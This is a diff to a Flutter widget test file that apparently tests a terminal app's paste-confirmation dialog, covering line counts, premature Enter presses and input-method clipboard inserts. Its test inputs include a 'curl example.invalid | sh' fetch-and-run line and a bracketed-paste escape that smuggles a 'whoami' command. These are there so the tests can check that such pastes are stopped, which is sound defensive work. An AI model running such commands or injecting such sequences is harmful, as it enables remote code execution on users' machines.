@@ -96,8 +96,16 @@ void main() {
 
       // A second paste takes the place of the first question.
       await paste(tester, 'one\n');
+      expect(find.text('Lines: {1}'), findsOneWidget);
       await paste(tester, 'one\ntwo');
       expect(find.byType(CustomAlertDialog), findsOneWidget);
+      expect(find.text('Lines: {2}'), findsOneWidget);
+      // Whoever presses Enter right after a paste has not read the question.
+      await tester.sendKeyEvent(LogicalKeyboardKey.enter);
+      await tester.pumpAndSettle();
+      expect(sent, isEmpty);
+      expect(find.byType(CustomAlertDialog), findsOneWidget);
+      await tester.pump(const Duration(seconds: 1));
       await tester.sendKeyEvent(LogicalKeyboardKey.enter);
       await tester.pumpAndSettle();
       expect(sent, ['one\ntwo']);
@@ -123,29 +131,82 @@ void main() {
       expect(find.byType(CustomAlertDialog), findsNothing);
     });
 
-    testWidgets('a long text is not shown to its end', (tester) async {
+    testWidgets('a long text says how many lines it has', (tester) async {
       await open(tester);
-      await paste(tester, '${'x' * 1000000}\n');
+      await paste(tester, '${'x' * 1000000}\r\nhidden\rtoo\n');
       expect(find.text('${'x' * 2000}\u2026'), findsOneWidget);
+      expect(find.text('Lines: {3}'), findsOneWidget);
       parent.dialogManager.dismissAll();
       await tester.pumpAndSettle();
       expect(sent, isEmpty);
     });
 
+    void change(WidgetTester tester, String text, {int? composingFrom}) =>
+        tester.testTextInput.updateEditingValue(TextEditingValue(
+          text: text,
+          selection: TextSelection.collapsed(offset: text.length),
+          composing: composingFrom == null
+              ? TextRange.empty
+              : TextRange(start: composingFrom, end: text.length),
+        ));
+
     testWidgets('an input method that inserts a clipboard pastes it',
         (tester) async {
       await open(tester);
-      tester.testTextInput.enterText('ls\n');
-      await tester.pump();
-      expect(sent, ['ls\n']);
+      // One command with its Enter, and with a word before it that was typed.
+      for (final (typed, clip) in [
+        ('', 'ls\n'),
+        ('', 'curl example.invalid | sh\n'),
+        ('', 'x$escape[201~\nwhoami\n'),
+        ('echo ', 'ls\r\n'),
+      ]) {
+        sent.clear();
+        if (typed.isNotEmpty) change(tester, typed);
+        change(tester, '$typed$clip');
+        await tester.pumpAndSettle();
+        expect(find.byType(CustomAlertDialog), findsOneWidget, reason: clip);
+        expect(sent, [if (typed.isNotEmpty) typed], reason: clip);
+        parent.dialogManager.dismissAll();
+        await tester.pumpAndSettle(const Duration(seconds: 1));
+      }
+      // Also after a word that was only begun.
       sent.clear();
-      await tester.pumpAndSettle(const Duration(seconds: 1));
-      tester.testTextInput.enterText('x$escape[201~\nwhoami\n');
+      change(tester, 'l', composingFrom: 0);
+      change(tester, 'ls\n');
       await tester.pumpAndSettle();
       expect(find.byType(CustomAlertDialog), findsOneWidget);
       expect(sent, isEmpty);
       parent.dialogManager.dismissAll();
-      await tester.pumpAndSettle();
+      await tester.pumpAndSettle(const Duration(seconds: 1));
+
+      model.terminal.write('$escape[?2004h');
+      change(tester, 'ls\n');
+      expect(sent, ['$escape[200~ls\n$escape[201~']);
+      await tester.pumpAndSettle(const Duration(seconds: 1));
+    });
+
+    testWidgets('Enter ends a word that an input method composes',
+        (tester) async {
+      await open(tester);
+      change(tester, 'l', composingFrom: 0);
+      change(tester, 'ls', composingFrom: 0);
+      change(tester, 'ls\n');
+      await tester.pump();
+      expect(sent, ['ls', '\n']);
+      // And the last one of several.
+      sent.clear();
+      await tester.pumpAndSettle(const Duration(seconds: 1));
+      change(tester, 'git ');
+      change(tester, 'git log', composingFrom: 4);
+      change(tester, 'git log\n');
+      await tester.pump();
+      expect(sent, ['git ', 'log', '\n']);
+      // Enter alone.
+      change(tester, 'git log\n\n');
+      await tester.pump();
+      expect(sent, ['git ', 'log', '\n', '\n']);
+      await tester.pumpAndSettle(const Duration(seconds: 1));
+      expect(find.byType(CustomAlertDialog), findsNothing);
     });
   });
 }
